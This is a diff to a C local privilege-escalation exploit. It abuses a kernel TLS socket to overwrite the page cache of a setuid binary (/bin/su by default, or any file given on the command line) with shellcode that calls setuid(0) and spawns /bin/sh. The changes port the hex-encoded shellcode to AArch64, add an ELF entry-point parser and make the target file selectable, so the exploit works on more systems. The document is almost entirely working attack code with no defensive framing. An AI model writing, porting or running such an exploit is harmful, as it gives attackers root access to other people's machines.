@@ -37,7 +37,20 @@ static const unsigned char tls_crypto_info[40] = {
     0x03, 0x03, 0x33, 0 /* remaining 37 bytes zero-initialized */
 };
 
-// 34-byte x86-64 shellcode: setuid(0); execve("/bin/sh", argv, NULL).
+// setuid(0); execve("/bin/sh", argv, NULL), assembled for the target arch.
+#if defined(__aarch64__)
+// 52-byte AArch64 stub (syscalls: setuid=146, execve=221).
+static const char *PAYLOAD_HEX =
+    "000080d2" "481280d2" "010000d4"   // mov x0,#0; mov x8,#146; svc
+    "03010010"                          // adr x3, binsh
+    "020080d2"                          // mov x2,#0 (envp)
+    "ff0f1ff8" "e30f1ff8"               // str xzr,[sp,#-16]!; str x3,[sp,#-16]!
+    "e1030091" "e00303aa"               // mov x1,sp; mov x0,x3
+    "a81b80d2" "010000d4"               // mov x8,#221; svc
+    "2f62696e" "2f736800";              // "/bin/sh\0"
+#define PAYLOAD_LEN 52
+#else
+// 34-byte x86-64 stub.
 static const char *PAYLOAD_HEX =
     "31ff"
     "6a69" "58"
@@ -52,8 +65,8 @@ static const char *PAYLOAD_HEX =
     "4889e6"
     "6a3b" "58"
     "0f05";
-
 #define PAYLOAD_LEN 34
+#endif
 static unsigned char payload[PAYLOAD_LEN];
 
 #define TARGET "/bin/su"
@@ -118,17 +131,49 @@ static int first_wrong_byte(int target) {
     return -1;
 }
 
-int main(void) {
+// --- ELF64 helpers: map e_entry (a vaddr) to its file offset ---------------
+static uint16_t rd16(const unsigned char *p) { return (uint16_t)(p[0] | (p[1] << 8)); }
+static uint32_t rd32(const unsigned char *p) {
+    return (uint32_t)p[0] | ((uint32_t)p[1] << 8) | ((uint32_t)p[2] << 16) | ((uint32_t)p[3] << 24);
+}
+static uint64_t rd64(const unsigned char *p) {
+    return (uint64_t)rd32(p) | ((uint64_t)rd32(p + 4) << 32);
+}
+
+static int elf_entry_offset(int fd, uint64_t *out) {
+    unsigned char h[64];
+    if (pread(fd, h, sizeof(h), 0) != (ssize_t)sizeof(h)) return -1;
+    if (memcmp(h, "\x7f" "ELF", 4) || h[4] != 2 || h[5] != 1) return -1; // ELF64, LSB
+    uint64_t entry = rd64(h + 24);
+    uint64_t phoff = rd64(h + 32);
+    uint16_t phentsize = rd16(h + 54), phnum = rd16(h + 56);
+    for (uint16_t i = 0; i < phnum; i++) {
+        unsigned char ph[56];
+        off_t at = (off_t)(phoff + (uint64_t)i * phentsize);
+        if (pread(fd, ph, (size_t)phentsize, at) != (ssize_t)phentsize) continue;
+        if (rd32(ph) != 1) continue;                     // PT_LOAD
+        uint64_t off = rd64(ph + 8), vaddr = rd64(ph + 16), filesz = rd64(ph + 32);
+        if (entry >= vaddr && entry < vaddr + filesz) {
+            *out = off + (entry - vaddr);
+            return 0;
+        }
+    }
+    *out = entry; // PIE binaries with first PT_LOAD at vaddr 0: vaddr == file offset
+    return 0;
+}
+
+int main(int argc, char **argv) {
     decode_hex(PAYLOAD_HEX, payload, sizeof(payload));
 
+    // argv[1] = file to overwrite; no arg = /bin/su (original behaviour).
+    const char *target_path = (argc > 1 && argv[1][0]) ? argv[1] : TARGET;
+    fprintf(stderr, "[*] target: %s\n", target_path);
+
     // --- open the target and locate the code to overwrite -------------------
-    int target = open(TARGET, O_RDONLY);
+    int target = open(target_path, O_RDONLY);
     if (target < 0) die("open target");
 
-    unsigned char ebuf[8];
-    if (pread(target, ebuf, 8, 24) != 8) die("pread ELF entry");
-    entry_off = 0;
-    for (int i = 0; i < 8; i++) entry_off |= ((uint64_t)ebuf[i]) << (8 * i);
+    if (elf_entry_offset(target, &entry_off)) die("not a little-endian ELF64 target");
 
     // --- kTLS socket: loopback self-connect ---------------------------------
     sock_fd = socket(AF_INET, SOCK_STREAM, 0);
@@ -231,8 +276,8 @@ int main(void) {
     free(recv_buf);
     pthread_cancel(tid);
 
-    // /bin/su's page cache now begins with our shellcode; exec it to get root.
-    execl(TARGET, TARGET, (char *)NULL);
+    // The target's page cache now begins with our shellcode; exec it to get root.
+    execl(target_path, target_path, (char *)NULL);
     die("execl");
     return 1;
 }
